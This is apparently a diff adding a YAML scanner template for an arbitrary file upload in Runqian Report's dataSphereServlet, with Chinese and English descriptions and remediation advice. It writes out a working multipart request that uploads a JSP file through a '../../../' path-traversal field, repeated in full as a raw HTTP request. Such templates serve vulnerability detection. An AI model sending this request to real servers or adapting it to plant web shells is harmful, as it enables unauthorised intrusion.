@@ -1,0 +1,92 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0282
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: POST
+    Url: /demo/servlet/dataSphereServlet?action=38
+    Headers: |-
+      Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryAT7qVwFychEm0Dt7
+      Cookie: JSESSIONID=D46F0E193FBD9BC2FCFB32D684296765
+    PostData: |-
+      ------WebKitFormBoundaryAT7qVwFychEm0Dt7
+      Content-Disposition: form-data; name="openGrpxFile"; filename="1.jsp"
+      Content-Type: text/plain
+
+      <% out.println("123"); %>
+      ------WebKitFormBoundaryAT7qVwFychEm0Dt7
+      Content-Disposition: form-data; name="path"
+
+      ../../../
+      ------WebKitFormBoundaryAT7qVwFychEm0Dt7
+      Content-Disposition: form-data; name="saveServer"
+
+      1
+      ------WebKitFormBoundaryAT7qVwFychEm0Dt7--
+    AdditionalParams: ""
+    Remark: 探测请求（已归一化：去掉硬编码主机与浏览器噪声头）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: status
+    ResponseIndex: -1
+    Target: ""
+    Condition: contains_any
+    Content: |-
+      200
+      201
+      202
+      204
+      302
+    Logic: ""
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: 1.jsp
+    Logic: and
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 45
+Author: TestSecScan
+CweId: CWE-434
+CvssScore: "8.8"
+Fingerprint: ""
+Lang:
+  - java
+Tags:
+  - upload
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 润乾报表dataSphereServlet任意文件上传
+    Description: "```\nPOST /demo/servlet/dataSphereServlet?action=38 HTTP/1.1\nHost: \nContent-Length: 408\nCache-Control: max-age=0\nUpgrade-Insecure-Requests: 1\nContent-Type: multipart/form-data; boundary=----WebKitFormBoundaryAT7qVwFychEm0Dt7\nUser-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/123.0.0.0 Safari/537.36\nAccept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7\nReferer: http://127.0.0.1:6868/demo/raqsoft/guide/jsp/olap.jsp\nAccept-Encoding: gzip, deflate, br\nAccept-Language: zh-CN,zh;q=0.9\nCookie: JSESSIONID=D46F0E193FBD9BC2FCFB32D684296765\nConnection: close\n\n------WebKitFormBoundaryAT7qVwFychEm0Dt7\nContent-Disposition: form-data; name=\"openGrpxFile\"; filename=\"1.jsp\"\nContent-Type: text/plain\n\n<% out.println(\"123\"); %>\n------WebKitFormBoundaryAT7qVwFychEm0Dt7\nContent-Disposition: form-data; name=\"path\"\n\n../../../\n------WebKitFormBoundaryAT7qVwFychEm0Dt7\nContent-Disposition: form-data; name=\"saveServer\"\n\n1\n------WebKitFormBoundaryAT7qVwFychEm0Dt7--\n```\n![6bd4f09c49b722c1fca0f0b409775c0a](https://github.com/wy876/POC/assets/139549762/bd4e87b8-f8b4-41da-8f24-a\n上传请求里带的文件名是 `1.jsp`，**且**返回成功状态、响应体回显该文件名 → 判定服务端接受了这次上传（多数上传接口成功时返回文件路径/URL，其中含文件名）。\n本模版只证明「文件被接受」，**不等于可执行**——要证明 getshell 需要再访问上传后的路径（第二步），而语料里没有给出该路径，故未生成；若目标把请求体原样回显（表单回显页），会误报，请人工复核。"
+    Solution: 上传接口必须鉴权，并做白名单后缀 + Content-Type 双重校验；上传文件重命名（不保留用户文件名）、存到 Web 根目录之外；禁用上传目录的脚本解析（如 Nginx `location ^~ /uploads { }` 不转发给 PHP）。
+    AffectedProducts: 指纹：body="/raqsoft"
+  en:
+    Name: Runqian Report dataSphereServlet Arbitrary File Upload
+    Description: "```\nPOST /demo/servlet/dataSphereServlet?action=38 HTTP/1.1\nHost: \nContent-Length: 408\nCache-Control: max-age=0\nUpgrade-Insecure-Requests: 1\nContent-Type: multipart/form-data; boundary=----WebKitFormBoundaryAT7qVwFychEm0Dt7\nUser-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/123.0.0.0 Safari/537.36\nAccept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7\nReferer: http://127.0.0.1:6868/demo/raqsoft/guide/jsp/olap.jsp\nAccept-Encoding: gzip, deflate, br\nAccept-Language: zh-CN,zh;q=0.9\nCookie: JSESSIONID=D46F0E193FBD9BC2FCFB32D684296765\nConnection: close\n\n------WebKitFormBoundaryAT7qVwFychEm0Dt7\nContent-Disposition: form-data; name=\"openGrpxFile\"; filename=\"1.jsp\"\nContent-Type: text/plain\n\n<% out.println(\"123\"); %>\n------WebKitFormBoundaryAT7qVwFychEm0Dt7\nContent-Disposition: form-data; name=\"path\"\n\n../../../\n------WebKitFormBoundaryAT7qVwFychEm0Dt7\nContent-Disposition: form-data; name=\"saveServer\"\n\n1\n------WebKitFormBoundaryAT7qVwFychEm0Dt7--\n```\n![6bd4f09c49b722c1fca0f0b409775c0a](https://github.com/wy876/POC/assets/139549762/bd4e87b8-f8b4-41da-8f24-a\nThe upload request carries the file name `1.jsp`, **and** the response returns a success status and echoes that file name → the server accepted the upload (most upload endpoints return a file path/URL containing the file name on success).\nThis template only proves that the file was accepted, which **does not mean it is executable** — proving getshell would require visiting the uploaded path afterwards (a second step), which the corpus does not provide, so it was not generated; if the target echoes the request body verbatim (a form echo page), it will cause a false positive, please verify manually."
+    Solution: Upload endpoints must require authentication and enforce dual validation of whitelisted file extensions plus Content-Type; rename uploaded files (do not keep user-supplied file names) and store them outside the web root; disable script parsing in upload directories (e.g., Nginx `location ^~ /uploads { }` does not forward to PHP).
+    AffectedProducts: 'Fingerprint: body="/raqsoft"'
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://github.com/dontian122/POC
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
